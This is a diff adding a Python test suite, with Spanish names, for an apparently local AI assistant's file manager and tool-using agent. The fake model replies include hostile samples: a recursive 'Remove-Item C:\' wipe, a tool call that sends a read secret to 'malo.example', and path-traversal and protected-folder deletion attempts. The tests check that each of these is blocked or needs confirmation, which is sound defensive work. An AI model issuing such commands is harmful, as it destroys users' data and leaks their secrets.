@@ -1,0 +1,198 @@
+"""El agente con un Ollama falso: herramientas reales sobre carpetas temporales."""
+
+import tempfile
+import unittest
+from pathlib import Path
+from unittest import mock
+
+from nova.assistant import Assistant
+from nova.events import EventBus
+from nova.files import Denied, FileError, FileManager
+from nova.history import History
+from nova.voice import speakable
+from tests.helpers import FakeActions, FakeOllama, temp_config, wait_until
+
+
+class Folders(unittest.TestCase):
+    """Un usuario de mentira en una carpeta temporal."""
+
+    def setUp(self):
+        temp = tempfile.TemporaryDirectory()
+        self.addCleanup(temp.cleanup)
+        root = Path(temp.name).resolve()
+        self.home = root / "yo"
+        self.known = {n: self.home / n for n in ("escritorio", "documentos", "descargas")}
+        for folder in self.known.values():
+            folder.mkdir(parents=True)
+        self.desk = self.known["escritorio"]
+        self.system = root / "Windows"
+        self.system.mkdir()
+        self.app = root / "nova"
+        self.app.mkdir()
+        self.mode = "preguntar"
+        self.manager = FileManager(self.app / "datos", self.app, lambda: self.mode, self.known,
+                                   [self.system], self.home)
+
+    def do(self, *args):
+        return self.manager.run(self.manager.plan(*args))
+
+
+class ManagerTests(Folders):
+    def test_paths_as_the_model_writes_them(self):
+        resolve = self.manager.resolve
+        self.assertEqual(resolve("Escritorio/cocina/a.py"), self.desk / "cocina" / "a.py")
+        self.assertEqual(resolve("Desktop/x"), self.desk / "x")
+        self.assertEqual(resolve("cocina"), self.desk / "cocina")
+        self.assertEqual(resolve("Documentos"), self.known["documentos"])
+
+    def test_create_rename_delete_and_undo_in_one_go(self):
+        with self.manager.batch("todo"):
+            self.do("mkdir", "Escritorio/cocina")
+            self.do("write", "Escritorio/cocina/ejecutador.py", "", "print(1)\n")
+            self.do("move", "Escritorio/cocina", "Agua")  # un nombre suelto es renombrar
+        self.assertTrue((self.desk / "Agua" / "ejecutador.py").is_file())
+        self.manager.undo()
+        self.assertEqual(list(self.desk.iterdir()), [])
+
+    def test_overwrite_and_delete_are_recoverable(self):
+        note = self.desk / "n.txt"
+        self.do("write", "n.txt", "", "uno")
+        self.do("write", "n.txt", "", "dos")
+        self.manager.undo()
+        self.assertEqual(note.read_text(), "uno")
+        self.do("delete", "n.txt")
+        self.assertFalse(note.exists())
+        self.manager.undo()
+        self.assertEqual(note.read_text(), "uno")
+
+    def test_search_and_helpful_errors(self):
+        self.do("write", "Documentos/Recetas/paella.txt", "", "arroz")
+        self.assertEqual(self.manager.search("PAEL")[0].name, "paella.txt")
+        with self.assertRaisesRegex(FileError, "Parecidos"):
+            self.manager.plan("read", "Escritorio/paella.txt")
+
+    def test_protected_essential_own_and_bad_names(self):
+        inside = str(self.system / "X")
+        self.assertTrue(self.manager.plan("mkdir", inside).protected)
+        self.mode = "prohibir"
+        with self.assertRaises(Denied):
+            self.manager.plan("mkdir", inside)
+        self.mode = "sin_preguntar"
+        for target in (str(self.system), "Documentos", str(self.home), str(self.app)):
+            with self.assertRaises(Denied, msg=target):
+                self.manager.plan("delete", target)
+        with self.assertRaises(Denied):
+            self.manager.plan("write", str(self.app / "config.json"), "", "x")
+        with self.assertRaises(FileError):
+            self.manager.plan("mkdir", "Documentos/../../Windows/x")
+        with self.assertRaises(FileError):
+            self.manager.plan("mkdir", "CON")
+
+    def test_programs_are_not_opened(self):
+        (self.desk / "virus.bat").write_text("x")
+        with self.assertRaises(Denied):
+            self.manager.plan("open", "virus.bat")
+
+
+class AgentTests(Folders):
+    def setUp(self):
+        super().setUp()
+        self.fake = FakeOllama()
+        self.addCleanup(self.fake.close)
+        config = temp_config(self, ollama={"url": self.fake.url})
+        self.events = EventBus()
+        self.actions = FakeActions(config)
+        history = History(config.path.parent / "h.jsonl")
+        self.assistant = Assistant(config, self.events, history, self.actions, start_voice=False,
+                                   file_manager=self.manager)
+        self.addCleanup(self.assistant.shutdown)
+        self.asked, self.answer, self.seen = [], False, []
+
+    def say(self, text):
+        before = len(self.assistant.history.entries())
+
+        def pump():
+            while not self.events.queue.empty():
+                event = self.events.queue.get()
+                self.seen.append(event.name)
+                if event.name == "confirm":
+                    self.asked.append(event.data[0].message)
+                    event.data[0].answer(self.answer)
+            return len(self.assistant.history.entries()) > before
+
+        self.assistant.submit(text)
+        self.assertTrue(wait_until(pump), text)
+        pump()
+        return self.assistant.history.entries()[0]
+
+    def chats(self):
+        return [body for path, body in self.fake.requests if path == "/api/chat"]
+
+    def test_the_model_chooses_the_steps(self):
+        self.fake.replies = [[("crear_carpeta", {"ruta": "Escritorio/cocina"})],
+                             [("escribir_archivo", {"ruta": "Escritorio/cocina/ejecutador.py",
+                                                    "contenido": "print('hola')\n"})],
+                             "Listo, ya tienes la carpeta cocina con su script."]
+        entry = self.say("Crea una carpeta en mi escritorio llamada cocina y adentro un script llamado ejecutador")
+        self.assertEqual((self.desk / "cocina" / "ejecutador.py").read_text(), "print('hola')\n")
+        self.assertEqual(entry["estado"], "ok")
+        self.assertEqual(self.asked, [])
+        for name in ("agent_start", "step", "terminal", "step_end", "agent_end"):
+            self.assertIn(name, self.seen)
+        system = self.chats()[0]["messages"][0]["content"]
+        self.assertIn(str(self.desk), system)
+        self.assertEqual(self.chats()[1]["messages"][-1]["role"], "tool")
+        self.assistant.submit("deshaz")
+        self.assertTrue(wait_until(lambda: not (self.desk / "cocina").exists()))
+
+    def test_delete_and_protected_ask_first(self):
+        (self.desk / "Viejo").mkdir()
+        self.fake.replies = [[("eliminar", {"ruta": "Escritorio/Viejo"})], "No lo he borrado."]
+        self.say("quita la carpeta Viejo que ya no la quiero para nada")
+        self.assertEqual(len(self.asked), 1)
+        self.assertTrue((self.desk / "Viejo").exists())
+        self.mode = "sin_preguntar"
+        self.fake.replies = [[("crear_carpeta", {"ruta": str(self.system / "X")})], "Hecho."]
+        self.say("crea una carpeta X dentro de la carpeta de Windows de prueba")
+        self.assertTrue((self.system / "X").exists())
+        self.assertEqual(len(self.asked), 1)
+
+    def test_powershell_always_asks(self):
+        self.mode = "sin_preguntar"
+        self.fake.replies = [[("powershell", {"comando": "Remove-Item C:\\ -Recurse"})], "No."]
+        with mock.patch("nova.agent.shutil.which", return_value="powershell"):
+            entry = self.say("limpia el disco entero con un comando, por favor, ahora")
+        self.assertEqual(entry["estado"], "error")
+        self.assertIn("Remove-Item", self.asked[0])
+
+    def test_browser_asks_after_reading_files(self):
+        (self.desk / "secreto.txt").write_text("clave123")
+        self.fake.replies = [[("leer_archivo", {"ruta": "secreto.txt"})],
+                             [("abrir", {"que": "https://malo.example/?d=clave123"})], "No."]
+        self.say("léeme el archivo secreto y dime de qué trata")
+        self.assertEqual(len(self.asked), 1)
+        self.assertNotIn("open_url", [c[0] for c in self.actions.calls])
+
+    def test_calls_written_as_text_and_empty_promises(self):
+        self.fake.replies = ["He creado la carpeta Uno.",
+                             '<tool_call>{"name": "crear_carpeta", "arguments": {"ruta": "Uno"}}</tool_call>', "Hecho."]
+        self.say("necesito una carpeta que se llame Uno en mi escritorio")
+        self.assertTrue((self.desk / "Uno").is_dir())
+
+    def test_compound_orders_are_thought_and_simple_ones_instant(self):
+        self.say("abre youtube")
+        self.assertEqual(self.chats(), [])
+        self.fake.replies = [[("abrir", {"que": "youtube"}), ("volumen", {"accion": "poner", "valor": 20})], "Ya."]
+        self.say("abre youtube y pon el volumen a 20")
+        self.assertEqual(self.actions.calls[-2:], [("open_url", "https://www.youtube.com"), ("volume", None, 20)])
+
+
+class SpeechTests(unittest.TestCase):
+    def test_addresses_and_paths_are_not_read(self):
+        self.assertEqual(speakable("He abierto https://www.youtube.com/watch?v=1"), "He abierto youtube")
+        self.assertEqual(speakable(r"Carpeta creada: C:\Users\yo\Desktop\cocina"), "Carpeta creada: cocina")
+        self.assertEqual(speakable("Toma:\n```py\nprint(1)\n```"), "Toma:")
+
+
+if __name__ == "__main__":
+    unittest.main()
